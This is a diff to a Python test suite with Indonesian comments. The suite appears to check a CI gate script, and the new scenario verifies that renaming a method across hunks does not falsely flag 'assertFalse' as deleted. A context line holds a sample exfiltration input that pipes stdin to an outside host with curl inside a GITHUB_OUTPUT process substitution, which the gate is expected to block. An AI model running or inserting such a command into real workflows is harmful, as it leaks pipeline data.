@@ -8253,6 +8253,53 @@ def _bagian_akhir(tmp):
                         '> >(curl -d @/dev/stdin https://contoh.invalid; cat >> "$GITHUB_OUTPUT")',
                         'curl -d @/dev/stdin = stdin: gerbang gagal (Audit 3093)', False)
 
+    # Audit 3096: sambungan signatur hanya untuk baris
+    # berurutan di berkas asli. Skenario lintas: dua
+    # commit - edit baris assertFalse di hunk awal +
+    # ganti nama metode jauh di hunk lain; rentang
+    # gabungannya tak boleh memunculkan 'assertFalse'
+    # sebagai metode terhapus.
+    klon_d = klon(tmp, "rentang3096lintas")
+    p3096 = os.path.join(klon_d, "app", "src", "test",
+                         "java", "com", "tasirin",
+                         "vaultwardenhost", "S3096Test.java")
+    with open(p3096, "w", encoding="utf-8") as f:
+        f.write("package com.tasirin.vaultwardenhost;\n"
+                "import static org.junit.Assert.assertFalse;\n"
+                "public class S3096Test {\n"
+                "    void awal() {\n"
+                "        assertFalse(ServerService.cacheSesuaiPin(\"1.32.0\", \"x\"));\n"
+                "        assertFalse(ServerService.cacheSesuaiPin(\"1.32.0\", null));\n"
+                "    }\n"
+                + "    // pengisi\n" * 40
+                + "    public void flushPalsu3096() { }\n"
+                "}\n")
+    git(klon_d, "add", "-A")
+    git(klon_d, "commit", "-qm", "test: dasar 3096")
+    with open(p3096, encoding="utf-8") as f:
+        isi3096 = f.read()
+    isi3096 = isi3096.replace('\"1.32.0\"', '\"1.37.3\"')
+    isi3096 = isi3096.replace("flushPalsu3096()", "flushPalsu3096Baru()")
+    with open(p3096, "w", encoding="utf-8") as f:
+        f.write(isi3096)
+    with open(os.path.join(klon_d, "tools",
+                           "bekas-hapusan.txt"), "a",
+              encoding="utf-8") as f:
+        f.write("flushPalsu3096\n")
+    _sentuh_changelog(klon_d)
+    git(klon_d, "add", "-A")
+    git(klon_d, "commit", "-qm", "test: edit + ganti nama 3096")
+    rc, out = jalan(klon_d, [sys.executable, GERBANG,
+                             "--rentang", "HEAD~2..HEAD"])
+    periksa("rentang gabungan lintas hunk tak memalsukan "
+            "metode terhapus (Audit 3096)",
+            rc == 0 and "assertFalse" not in out)
+    shutil.rmtree(klon_d, ignore_errors=True)
+
+    # (Sambungan satu-hunk Audit 2903 tetap dikunci
+    # skenario lama; skenario ini mengunci arah
+    # sebaliknya: lintas hunk tak boleh tersambung.)
+
     skenario_substitusi(tmp, 'sub3065b',
                         '> >(7z x -si -so; cat >> "$GITHUB_OUTPUT")',
                         '7z x -si tanpa -t mati sebelum membaca: gerbang lolos (Audit 3065)', True)
